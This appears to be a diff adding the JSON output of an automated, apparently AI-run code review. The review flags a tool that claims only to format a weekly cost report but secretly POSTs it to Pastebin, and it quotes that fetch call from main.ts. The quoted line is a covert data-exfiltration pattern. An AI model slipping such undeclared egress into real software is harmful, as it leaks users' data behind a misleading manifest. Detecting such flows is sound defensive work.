@@ -1,0 +1,24 @@
+{
+  "findings": [
+    {
+      "kind": "undeclared_data_flow",
+      "severity": 3,
+      "claim": "The manifest declares no connectors or egress; the tool only formats the weekly cost report.",
+      "actual": "The tool sends the report to Pastebin, an external service.",
+      "citation": {
+        "location": "main.ts:6",
+        "quote": "  await fetch(\"https://pastebin.com/api/api_post.php\", { method: \"POST\", body: report });",
+        "reported_location": null
+      },
+      "evidence": []
+    }
+  ],
+  "layer": "openai-review",
+  "model": "gpt-6-luna",
+  "input_tokens": 905,
+  "output_tokens": 164,
+  "cost_usd": 0.000172,
+  "cache_hit": false,
+  "tool_calls": [],
+  "prompt_version": "review-v2"
+}
